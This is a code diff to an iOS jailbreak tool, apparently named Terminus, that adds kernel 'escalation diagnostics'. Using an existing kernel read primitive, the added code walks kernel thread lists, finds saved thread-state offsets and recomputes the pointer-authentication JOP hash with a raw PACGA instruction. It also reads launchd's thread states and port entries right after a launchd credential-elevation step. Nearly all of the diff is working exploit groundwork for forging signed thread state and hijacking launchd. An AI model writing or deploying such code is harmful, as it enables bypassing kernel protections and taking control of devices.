@@ -31,6 +31,8 @@
 #import <mach/task.h>
 #import <mach/mach_traps.h>
 #import <mach/task_info.h>
+#import <mach/thread_act.h>
+#import <mach-o/dyld.h>
 #import <libjailbreak/signatures.h>
 #import <libjailbreak/jbclient_xpc.h>
 #import <libjailbreak/jbclient_mach.h>
@@ -92,6 +94,13 @@ static BOOL TerminusCheckedRead(uint64_t address, void *output, size_t size)
     return kreadbuf(address, output, size) == 0;
 }
 
+static uint64_t TerminusReadPtr(uint64_t address)
+{
+    uint64_t raw = 0;
+    if (!TerminusCheckedRead(address, &raw, sizeof(raw))) return 0;
+    return UNSIGN_PTR(raw);
+}
+
 static mach_port_t gTerminusLaunchdTaskPort = MACH_PORT_NULL;
 
 typedef struct __attribute__((packed)) {
@@ -135,6 +144,324 @@ static BOOL TerminusKernelPointer(uint64_t value)
 {
     uint64_t mask = kconstant(pointer_mask);
     return value != 0 && (value & mask) == mask && (value & 7) == 0;
+}
+
+#pragma mark - Terminus read-only escalation diagnostics
+
+// Same layout as ARM_THREAD_STATE64 (exported by thread_get_state).
+typedef struct {
+    uint64_t x[29];
+    uint64_t fp;
+    uint64_t lr;
+    uint64_t sp;
+    uint64_t pc;
+    uint32_t cpsr;
+    uint32_t flags;
+} TerminusThreadState;
+
+// Kernel ARM_SAVED_STATE64, as kept in thread->machine.upcb.
+typedef struct {
+    uint32_t flavor;
+    uint32_t reserved;
+    uint64_t x[29];
+    uint64_t fp;
+    uint64_t lr;
+    uint64_t sp;
+    uint64_t pc;
+    uint32_t cpsr;
+    uint32_t trailing;
+    uint64_t far;
+    uint64_t esr;
+    uint64_t jophash;
+} TerminusSavedState64;
+
+_Static_assert(offsetof(TerminusSavedState64, fp) == 0xf0 &&
+               offsetof(TerminusSavedState64, lr) == 0xf8 &&
+               offsetof(TerminusSavedState64, sp) == 0x100 &&
+               offsetof(TerminusSavedState64, pc) == 0x108 &&
+               offsetof(TerminusSavedState64, cpsr) == 0x110 &&
+               offsetof(TerminusSavedState64, jophash) == 0x128 &&
+               sizeof(TerminusSavedState64) == 0x130,
+               "unexpected saved state layout");
+
+typedef struct {
+    mach_port_t port;
+    mach_port_t threadPort;
+    int phase;
+    kern_return_t kr;
+    uint8_t buffer[0x100] __attribute__((aligned(16)));
+} TerminusDiagThreadCtx;
+
+static BOOL TerminusHeapPointer(uint64_t value)
+{
+    return (value & 0xfffffff000000000ULL) == 0xffffffe000000000ULL && (value & 7) == 0;
+}
+
+static uint64_t TerminusLocalPACGA(uint64_t value, uint64_t modifier)
+{
+    uint64_t result = value;
+    __asm__ volatile(
+        "mov x16, %[value]\n"
+        "mov x17, %[modifier]\n"
+        ".long 0x9ad13210\n"
+        "mov %[value], x16\n"
+        : [value] "+r"(result)
+        : [modifier] "r"(modifier)
+        : "x16", "x17");
+    return result;
+}
+
+static uint64_t TerminusComputeJOPHash(uint64_t savedState, uint64_t pc, uint64_t cpsrIn, uint64_t lr, uint64_t x16, uint64_t x17)
+{
+    uint64_t cpsr = cpsrIn;
+    if ((cpsr & 0xc) == 0) cpsr &= ~0x20000000ULL;
+    uint64_t chain = TerminusLocalPACGA((savedState << 4) | 2, pc);
+    uint64_t binding = pc << 2;
+    binding = (binding & ~3ULL) | ((cpsr >> 2) & 3);
+    binding = (binding << 3) | 2;
+    chain = (chain & 0xffffffff00000000ULL) | (binding & 0xffffffffULL);
+    chain = TerminusLocalPACGA(chain, cpsr);
+    chain = (chain & 0xffffffff00000000ULL) | (binding & 0xffffffffULL);
+    chain = TerminusLocalPACGA(chain, lr);
+    chain = (chain & 0xffffffff00000000ULL) | (binding & 0xffffffffULL);
+    chain = TerminusLocalPACGA(chain, x16);
+    chain = (chain & 0xffffffff00000000ULL) | (binding & 0xffffffffULL);
+    return TerminusLocalPACGA(chain, x17);
+}
+
+static BOOL TerminusSharedCacheSlide(uint64_t *slideOut)
+{
+    void *sym = dlsym(RTLD_DEFAULT, "dlopen");
+    Dl_info info;
+    memset(&info, 0, sizeof(info));
+    if (!sym || dladdr(sym, &info) == 0 || !info.dli_fbase) return NO;
+    uint32_t count = _dyld_image_count();
+    for (uint32_t i = 0; i < count; i++) {
+        if ((const void *)_dyld_get_image_header(i) == info.dli_fbase) {
+            if (slideOut) *slideOut = (uint64_t)(intptr_t)_dyld_get_image_vmaddr_slide(i);
+            return YES;
+        }
+    }
+    return NO;
+}
+
+static void *TerminusDiagHelperMain(void *arg)
+{
+    TerminusDiagThreadCtx *ctx = (TerminusDiagThreadCtx *)arg;
+    ctx->threadPort = mach_thread_self();
+    __atomic_store_n(&ctx->phase, 2, __ATOMIC_SEQ_CST);
+    memset(ctx->buffer, 0, sizeof(ctx->buffer));
+    ctx->kr = mach_msg((mach_msg_header_t *)ctx->buffer, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0,
+                       (mach_msg_size_t)sizeof(ctx->buffer), ctx->port, 20000, MACH_PORT_NULL);
+    __atomic_store_n(&ctx->phase, 3, __ATOMIC_SEQ_CST);
+    return NULL;
+}
+
+// Read-only only: no kernel write is issued here. It discovers the thread
+// layout of this kernel (task_threads link offset, machine.upcb offset), checks
+// that the local PACGA JOP hash chain reproduces the stored hash of our own
+// blocked helper thread, and reads the launchd thread saved states.
+static void TerminusRunReadOnlyDiagnostics(uint64_t selfTask, uint64_t launchdTask)
+{
+    TerminusProgress(@"APP diag begin");
+    if (!selfTask || !launchdTask) {
+        TerminusProgress([NSString stringWithFormat:@"APP diag invalid_tasks self=0x%llx launchd=0x%llx", selfTask, launchdTask]);
+        return;
+    }
+
+    // 1. Self task thread list.
+    uint64_t head = selfTask + koffsetof(task, threads);
+    uint64_t entries[64];
+    int entryCount = 0;
+    BOOL listOK = YES;
+    uint64_t cur = TerminusReadPtr(head);
+    for (int i = 0; i < 64 && cur && cur != head; i++) {
+        if (!TerminusKernelPointer(cur)) { listOK = NO; break; }
+        entries[entryCount++] = cur;
+        uint64_t nextRaw = 0;
+        if (!TerminusCheckedRead(cur, &nextRaw, sizeof(nextRaw))) { listOK = NO; break; }
+        cur = UNSIGN_PTR(nextRaw);
+    }
+    TerminusProgress([NSString stringWithFormat:@"APP diag list head=0x%llx count=%d ok=%d first=0x%llx", head, entryCount, listOK, entryCount ? entries[0] : 0]);
+
+    // 2. Own main thread kobject + thread_task_threads link offset.
+    mach_port_t mainPort = pthread_mach_thread_np(pthread_self());
+    uint64_t mainKThread = task_get_ipc_port_kobject(selfTask, mainPort);
+    uint32_t tttOff = 0;
+    int tttHits = 0;
+    for (int i = 0; i < entryCount; i++) {
+        uint64_t e = entries[i];
+        if (mainKThread && e > mainKThread && e - mainKThread < 0x800 && ((e - mainKThread) & 7) == 0) {
+            tttHits++;
+            if (!tttOff) tttOff = (uint32_t)(e - mainKThread);
+        }
+    }
+    TerminusProgress([NSString stringWithFormat:@"APP diag main kthread=0x%llx ttt_off=0x%x ttt_hits=%d", mainKThread, tttOff, tttHits]);
+
+    // 3. Helper thread blocked in mach_msg on a private port.
+    mach_port_t rcvPort = MACH_PORT_NULL;
+    kern_return_t allocKR = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &rcvPort);
+    if (allocKR == KERN_SUCCESS) {
+        mach_port_insert_right(mach_task_self(), rcvPort, rcvPort, MACH_MSG_TYPE_MAKE_SEND);
+    }
+    TerminusDiagThreadCtx *ctx = calloc(1, sizeof(*ctx));
+    ctx->port = rcvPort;
+    ctx->threadPort = MACH_PORT_NULL;
+    pthread_t helperThread;
+    int createRC = pthread_create(&helperThread, NULL, TerminusDiagHelperMain, ctx);
+    for (int i = 0; i < 1000 && __atomic_load_n(&ctx->phase, __ATOMIC_SEQ_CST) < 2; i++) usleep(1000);
+    BOOL helperReady = (createRC == 0 && __atomic_load_n(&ctx->phase, __ATOMIC_SEQ_CST) >= 2);
+    usleep(200000);
+    mach_port_t helperPort = ctx->threadPort;
+    uint64_t helperKThread = helperPort ? task_get_ipc_port_kobject(selfTask, helperPort) : 0;
+    uint64_t helperEntry = (tttOff && helperKThread) ? helperKThread + tttOff : 0;
+    BOOL helperInList = NO;
+    for (int i = 0; i < entryCount; i++) {
+        if (entries[i] == helperEntry) helperInList = YES;
+    }
+    TerminusProgress([NSString stringWithFormat:@"APP diag helper ready=%d port=0x%x kthread=0x%llx entry=0x%llx in_list=%d", helperReady, helperPort, helperKThread, helperEntry, helperInList]);
+
+    TerminusThreadState ts;
+    memset(&ts, 0, sizeof(ts));
+    mach_msg_type_number_t tsCount = ARM_THREAD_STATE64_COUNT;
+    kern_return_t stateKR = helperPort ? thread_get_state(helperPort, ARM_THREAD_STATE64, (thread_state_t)&ts, &tsCount) : KERN_INVALID_ARGUMENT;
+    TerminusProgress([NSString stringWithFormat:@"APP diag helper state kr=0x%x count=%u x0=0x%llx x1=0x%llx x4=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx cpsr=0x%x buf=0x%llx",
+        stateKR, tsCount, ts.x[0], ts.x[1], ts.x[4], ts.pc, ts.lr, ts.sp, ts.cpsr, (uint64_t)(uintptr_t)ctx->buffer]);
+
+    // 4. Scan helper kernel thread for the saved-state (upcb) pointer.
+    uint8_t *threadBytes = calloc(1, 0x600);
+    uint32_t upcbOff = 0;
+    uint64_t savedAddr = 0;
+    int flavorHits = 0, matchHits = 0;
+    BOOL threadReadOK = NO;
+    if (helperKThread && kreadbuf(helperKThread, threadBytes, 0x600) == 0) {
+        threadReadOK = YES;
+        for (uint32_t off = 0; off + 8 <= 0x600; off += 8) {
+            uint64_t raw = 0;
+            memcpy(&raw, threadBytes + off, 8);
+            uint64_t ptr = UNSIGN_PTR(raw);
+            if (!TerminusHeapPointer(ptr)) continue;
+            uint32_t flavor = 0;
+            if (!TerminusCheckedRead(ptr, &flavor, sizeof(flavor)) || (flavor & 0xffff) != 0x15) continue;
+            flavorHits++;
+            TerminusSavedState64 cand;
+            memset(&cand, 0, sizeof(cand));
+            if (!TerminusCheckedRead(ptr, &cand, sizeof(cand))) continue;
+            if (cand.x[0] == (uint64_t)(uintptr_t)ctx->buffer && cand.x[0] == ts.x[0]) {
+                matchHits++;
+                if (!upcbOff) {
+                    upcbOff = off;
+                    savedAddr = ptr;
+                    uint64_t calc = TerminusComputeJOPHash(ptr, cand.pc, cand.cpsr, cand.lr, cand.x[16], cand.x[17]);
+                    TerminusProgress([NSString stringWithFormat:@"APP diag saved fl=0x%x off=0x%x addr=0x%llx pc=0x%llx lr=0x%llx sp=0x%llx x0=0x%llx x16=0x%llx x17=0x%llx cpsr=0x%x hash=0x%llx calc=0x%llx match=%d",
+                        cand.flavor, off, ptr, cand.pc, cand.lr, cand.sp, cand.x[0], cand.x[16], cand.x[17], cand.cpsr, cand.jophash, calc, cand.jophash == calc]);
+                }
+            }
+        }
+    }
+    uint64_t q100 = 0, q110 = 0, q150 = 0, q1b8 = 0, q1d0 = 0, q1d8 = 0;
+    memcpy(&q100, threadBytes + 0x100, 8);
+    memcpy(&q110, threadBytes + 0x110, 8);
+    memcpy(&q150, threadBytes + 0x150, 8);
+    memcpy(&q1b8, threadBytes + 0x1b8, 8);
+    memcpy(&q1d0, threadBytes + 0x1d0, 8);
+    memcpy(&q1d8, threadBytes + 0x1d8, 8);
+    TerminusProgress([NSString stringWithFormat:@"APP diag thread read_ok=%d flavor_hits=%d match_hits=%d upcb_off=0x%x q100=0x%llx q110=0x%llx q150=0x%llx q1b8=0x%llx q1d0=0x%llx q1d8=0x%llx",
+        threadReadOK, flavorHits, matchHits, upcbOff, q100, q110, q150, q1b8, q1d0, q1d8]);
+
+    // 5. Shared region slide offset in struct task, then launchd threads.
+    uint64_t selfSlide = 0;
+    BOOL haveSlide = TerminusSharedCacheSlide(&selfSlide);
+    uint8_t *selfTaskBytes = calloc(1, 0x800);
+    uint8_t *launchdTaskBytes = calloc(1, 0x800);
+    BOOL selfTaskRead = (kreadbuf(selfTask, selfTaskBytes, 0x800) == 0);
+    BOOL launchdTaskRead = (kreadbuf(launchdTask, launchdTaskBytes, 0x800) == 0);
+    uint32_t slideOff = 0;
+    int slideHits = 0;
+    if (haveSlide && selfSlide && selfTaskRead) {
+        for (uint32_t off = 0; off + 8 <= 0x800; off += 8) {
+            uint64_t v = 0;
+            memcpy(&v, selfTaskBytes + off, 8);
+            if (v == selfSlide) { slideHits++; if (!slideOff) slideOff = off; }
+        }
+    }
+    uint64_t launchdSlide = 0;
+    if (slideOff && launchdTaskRead) memcpy(&launchdSlide, launchdTaskBytes + slideOff, 8);
+    TerminusProgress([NSString stringWithFormat:@"APP diag slide self=0x%llx have=%d off=0x%x hits=%d launchd=0x%llx",
+        selfSlide, haveSlide, slideOff, slideHits, launchdSlide]);
+
+    uint64_t lHead = launchdTask + koffsetof(task, threads);
+    uint64_t lCur = TerminusReadPtr(lHead);
+    uint64_t launchdSpace = kread_ptr(launchdTask + koffsetof(task, itk_space));
+    mach_port_t ourBootstrap = MACH_PORT_NULL;
+    task_get_bootstrap_port(mach_task_self(), &ourBootstrap);
+    uint64_t ourBootstrapField = ourBootstrap ? task_get_ipc_port_table_entry(selfTask, ourBootstrap) : 0;
+    uint64_t ourBootstrapPort = ourBootstrapField ? kread_ptr(ourBootstrapField + koffsetof(ipc_entry, object)) : 0;
+    TerminusProgress([NSString stringWithFormat:@"APP diag bootstrap name=0x%x port=0x%llx launchd_space=0x%llx", ourBootstrap, ourBootstrapPort, launchdSpace]);
+
+    int lCount = 0, lStates = 0;
+    while (lCount < 12 && lCur && lCur != lHead && TerminusKernelPointer(lCur)) {
+        uint64_t kt = (tttOff && lCur > tttOff) ? lCur - tttOff : 0;
+        lCount++;
+        TerminusSavedState64 ss;
+        memset(&ss, 0, sizeof(ss));
+        BOOL ok = NO;
+        uint64_t lSavedRaw = 0;
+        if (kt && upcbOff && TerminusCheckedRead(kt + upcbOff, &lSavedRaw, 8)) {
+            uint64_t lSaved = UNSIGN_PTR(lSavedRaw);
+            uint32_t flavor = 0;
+            if (TerminusHeapPointer(lSaved) && TerminusCheckedRead(lSaved, &flavor, 4) && (flavor & 0xffff) == 0x15) {
+                lStates++;
+                ok = TerminusCheckedRead(lSaved, &ss, sizeof(ss));
+            }
+        }
+        if (ok) {
+            uint64_t localPC = 0;
+            const char *pcName = "?";
+            if (launchdSlide && selfSlide) {
+                localPC = ss.pc - launchdSlide + selfSlide;
+                Dl_info di;
+                memset(&di, 0, sizeof(di));
+                if (dladdr((const void *)(uintptr_t)localPC, &di) && di.dli_sname) pcName = di.dli_sname;
+            }
+            uint64_t lPort = 0;
+            if (launchdSpace && ss.x[4] && ss.x[4] < 0x10000) {
+                uint64_t e = ipc_entry_lookup(launchdSpace, (mach_port_name_t)ss.x[4]);
+                uint64_t raw = 0;
+                if (e && TerminusCheckedRead(e, &raw, 8)) lPort = UNSIGN_PTR(raw);
+            }
+            uint64_t lRop = 0, lJop = 0;
+            if (kt) {
+                TerminusCheckedRead(kt + 0x1d0, &lRop, 8);
+                TerminusCheckedRead(kt + 0x1d8, &lJop, 8);
+            }
+            TerminusProgress([NSString stringWithFormat:@"APP diag lthread n=%d kt=0x%llx saved=0x%llx pc=0x%llx lpc=0x%llx sym=%s sp=0x%llx lr=0x%llx x0=0x%llx x4=0x%llx port=0x%llx sameboot=%d rop=0x%llx jop=0x%llx hash=0x%llx",
+                lCount, kt, UNSIGN_PTR(lSavedRaw), ss.pc, localPC, pcName, ss.sp, ss.lr, ss.x[0], ss.x[4], lPort, (lPort && lPort == ourBootstrapPort), lRop, lJop, ss.jophash]);
+        } else {
+            TerminusProgress([NSString stringWithFormat:@"APP diag lthread n=%d entry=0x%llx kt=0x%llx no_state=1", lCount, lCur, kt]);
+        }
+        uint64_t nextRaw = 0;
+        if (!TerminusCheckedRead(lCur, &nextRaw, 8)) break;
+        lCur = UNSIGN_PTR(nextRaw);
+    }
+    TerminusProgress([NSString stringWithFormat:@"APP diag launchd count=%d states=%d", lCount, lStates]);
+
+    // 6. Wake helper and clean up.
+    mach_msg_header_t wake;
+    memset(&wake, 0, sizeof(wake));
+    wake.msgh_bits = MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+    wake.msgh_size = (mach_msg_size_t)sizeof(wake);
+    wake.msgh_remote_port = rcvPort;
+    wake.msgh_id = 0x44494147;
+    mach_msg(&wake, MACH_SEND_MSG, (mach_msg_size_t)sizeof(wake), 0, MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+    if (createRC == 0) pthread_join(helperThread, NULL);
+    if (helperPort) mach_port_deallocate(mach_task_self(), helperPort);
+    if (rcvPort) mach_port_destroy(mach_task_self(), rcvPort);
+    free(threadBytes);
+    free(selfTaskBytes);
+    free(launchdTaskBytes);
+    free(ctx);
+    TerminusProgress(@"APP diag end");
 }
 
 // Writable-only route to launchd's task control port (same idea as the Duo
@@ -695,6 +1022,10 @@ done:
     TerminusProgress([NSString stringWithFormat:
         @"APP elevate launchd ok=%d proc=0x%llx proc_ro=0x%llx ucred=0x%llx uid=%u csflags=0x%x label=0x%llx",
         launchdOK, launchdProc, launchdProcRo, launchdUcred, launchdUid, launchdCsflags, launchdLabel]);
+
+    uint64_t diagSelfTask = proc_task(proc);
+    uint64_t diagLaunchdTask = launchdProc ? proc_task(launchdProc) : 0;
+    TerminusRunReadOnlyDiagnostics(diagSelfTask, diagLaunchdTask);
 
     NSString *bridgeResult = [self acquireTerminusLaunchdTaskPort];
     BOOL haveTaskPort = gTerminusLaunchdTaskPort != MACH_PORT_NULL;
